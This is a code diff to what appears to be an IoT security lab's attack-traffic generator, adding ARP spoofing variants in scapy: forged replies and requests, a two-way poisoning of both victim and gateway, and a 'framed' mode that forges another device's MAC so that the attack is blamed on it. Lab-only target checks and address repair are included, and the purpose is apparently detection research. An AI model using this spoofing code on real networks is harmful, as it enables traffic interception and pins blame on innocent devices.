@@ -73,6 +73,10 @@ BENIGN_AUTH_EVERY = int(os.environ.get("BENIGN_AUTH_EVERY", "25"))
 COAP_PEER = os.environ.get("COAP_PEER") or BROKER_HOST.rsplit(".", 1)[0] + ".32"       # upstream services: an iot_lan peer would not cross the gateway
 ARP_CLAIM_IP = os.environ.get("ARP_CLAIM_IP") or "10.10.1.254"
 ARP_VICTIM_IP = os.environ.get("ARP_VICTIM_IP", "")         # empty: broadcast
+ARP_OPS = tuple(int(x) for x in (os.environ.get("ARP_OPS") or "2").split(",") if x.strip())  # forged messages, cycled: 2 reply, 1 request
+ARP_TWO_WAY = os.environ.get("ARP_TWO_WAY", "0") == "1"     # also tell the gateway the victim is at our MAC (needs one victim)
+ARP_DISGUISE = os.environ.get("ARP_DISGUISE", "")          # "", "sender" (forge the Ethernet source), "framed" (also claim that device's MAC)
+ARP_DISGUISE_IP = os.environ.get("ARP_DISGUISE_IP", "")    # the other device whose MAC is borrowed
 MODBUS_PEER = os.environ.get("MODBUS_PEER") or BROKER_HOST.rsplit(".", 1)[0] + ".22"
 SPORTS = tuple(int(p) for p in (os.environ.get("ATTACK_SPORTS") or "1024-65535").split("-"))
 SCAN_BIND = bool(os.environ.get("ATTACK_SPORTS"))           # connect() scans pick a kernel port unless a range is set
@@ -382,8 +386,22 @@ def benign_phase(seconds, tag):
     log("benign_phase_stop", phase=tag, publishes=n)
 
 
+def relays():
+    """Does this host forward other devices' packets? Set by the compose file, not by the attack (ADR-015)."""
+    try:
+        with open("/proc/sys/net/ipv4/ip_forward") as f:
+            return f.read().strip() == "1"
+    except OSError:
+        return False
+
+
 def arp_spoof():
-    """Forged ARP replies for DURATION_S, then the true address four times. own_mac in the log is the ground truth."""
+    """Forged ARP for DURATION_S, then the true addresses. own_mac in the log is the ground truth.
+
+    Variants (COV-2 protocol): replies and/or requests, cycled through ARP_OPS; a two-way attack that also tells the
+    gateway the victim is at our MAC (ARP_TWO_WAY, one victim only); and a disguise that sends from another device's
+    MAC, "sender" (Ethernet source only, so the fact names nobody) or "framed" (that device's MAC is claimed too, so
+    the fact accuses it). The repair always restores the true addresses under our own identity."""
     from scapy.all import ARP, Ether, conf, get_if_hwaddr, getmacbyip, sendp
 
     own_ip = os.environ.get("OWN_IP", "10.10.1.66")
@@ -391,28 +409,49 @@ def arp_spoof():
     for ip in filter(None, (ARP_CLAIM_IP, ARP_VICTIM_IP)):   # beyond the own subnet the router's MAC would be learned and "repaired" to
         if ip_address(ip) not in lan or ip in (own_ip, ARP_CLAIM_IP if ip is ARP_VICTIM_IP else None):
             raise SystemExit(f"attack.py: {ip} is not another device of the own subnet, nothing sent")
+    if ARP_TWO_WAY and not ARP_VICTIM_IP:
+        raise SystemExit("attack.py: a two-way attack needs one victim, not broadcast; nothing sent")
     own, true = get_if_hwaddr(conf.iface), getmacbyip(ARP_CLAIM_IP)
-    dst = getmacbyip(ARP_VICTIM_IP) if ARP_VICTIM_IP else "ff:ff:ff:ff:ff:ff"
-    if not true or not dst or true == own:
+    victim_mac = getmacbyip(ARP_VICTIM_IP) if ARP_VICTIM_IP else "ff:ff:ff:ff:ff:ff"
+    sender = forged = own
+    if ARP_DISGUISE:
+        in_lan = ARP_DISGUISE_IP and ip_address(ARP_DISGUISE_IP) in lan
+        dmac = getmacbyip(ARP_DISGUISE_IP) if in_lan else None
+        if not dmac or dmac == own or ARP_DISGUISE_IP in (own_ip, ARP_CLAIM_IP, ARP_VICTIM_IP):
+            log("error", reason="disguise device not resolved in the subnet; nothing sent", disguise_ip=ARP_DISGUISE_IP)
+            return
+        sender = dmac                                        # the Ethernet source we forge
+        forged = dmac if ARP_DISGUISE == "framed" else own  # "framed" also claims that device's MAC, so the fact accuses it
+    if not true or not victim_mac or true == own:
         log("error", reason="address not resolved, so it could not be repaired; nothing sent", claimed_ip=ARP_CLAIM_IP, victim_ip=ARP_VICTIM_IP)
         return
-    frames = [0]
+    c = {"frames": 0, "visible": 0}
 
-    def send(mac):
-        sendp(Ether(src=own, dst=dst) / ARP(op=2, hwsrc=mac, psrc=ARP_CLAIM_IP, hwdst=dst if ARP_VICTIM_IP else mac, pdst=ARP_VICTIM_IP or ARP_CLAIM_IP), verbose=0)
+    def one(op, src, dst_mac, hwsrc, psrc, pdst):
+        sendp(Ether(src=src, dst=dst_mac) / ARP(op=op, hwsrc=hwsrc, psrc=psrc, hwdst=dst_mac, pdst=pdst), verbose=0)
+        c["frames"] += 1
+        c["visible"] += dst_mac in ("ff:ff:ff:ff:ff:ff", true)   # the gateway sees broadcasts and frames sent to it
 
-    def forge(_):
-        send(own)
-        frames[0] += 1
+    def forge(i):
+        op = ARP_OPS[i % len(ARP_OPS)]
+        one(op, sender, victim_mac, forged, ARP_CLAIM_IP, ARP_VICTIM_IP or ARP_CLAIM_IP)   # victim(s): the gateway is at us
+        if ARP_TWO_WAY:
+            one(op, sender, true, forged, ARP_VICTIM_IP, ARP_CLAIM_IP)                      # gateway: the victim is at us
 
-    log("arpspoof_begin", claimed_ip=ARP_CLAIM_IP, claimed_mac=true, own_mac=own, victim_ip=ARP_VICTIM_IP or "broadcast", rate_pps=min(RATE_PPS, MAX_PPS))
+    def repair():
+        one(2, own, victim_mac, true, ARP_CLAIM_IP, ARP_VICTIM_IP or ARP_CLAIM_IP)
+        if ARP_TWO_WAY:
+            one(2, own, true, getmacbyip(ARP_VICTIM_IP), ARP_VICTIM_IP, ARP_CLAIM_IP)
+
+    log("arpspoof_begin", claimed_ip=ARP_CLAIM_IP, claimed_mac=true, own_mac=own, forged_mac=forged, sender_mac=sender,
+        victim_ip=ARP_VICTIM_IP or "broadcast", two_way=ARP_TWO_WAY, relay=relays(), ops=list(ARP_OPS), rate_pps=min(RATE_PPS, MAX_PPS))
     try:
         paced_loop(paced(RATE_PPS), DURATION_S, forge)
     finally:
-        log("arpspoof_end", frames=frames[0])
+        log("arpspoof_end", frames=c["frames"], visible=c["visible"])
         for _ in range(4):       # Linux ignores a changed address for 1 s after the last change
             time.sleep(1.2)
-            send(true)
+            repair()
         log("arp_repair_sent", claimed_ip=ARP_CLAIM_IP, mac=true)
 
 
@@ -487,7 +526,7 @@ def lab_only(*targets):
 
 
 def main():
-    lab_only(TARGET_IP, SWEEP_CIDRS, BROKER_HOST, COAP_PEER, MODBUS_PEER, ARP_CLAIM_IP, ARP_VICTIM_IP or ARP_CLAIM_IP)
+    lab_only(TARGET_IP, SWEEP_CIDRS, BROKER_HOST, COAP_PEER, MODBUS_PEER, ARP_CLAIM_IP, ARP_VICTIM_IP or ARP_CLAIM_IP, ARP_DISGUISE_IP or ARP_CLAIM_IP)
     log("start", family=ATTACK_FAMILY, start_offset_s=START_OFFSET_S, seed=SEED)
     if BENIGN_PHASE:
         benign_phase(START_OFFSET_S, "before")
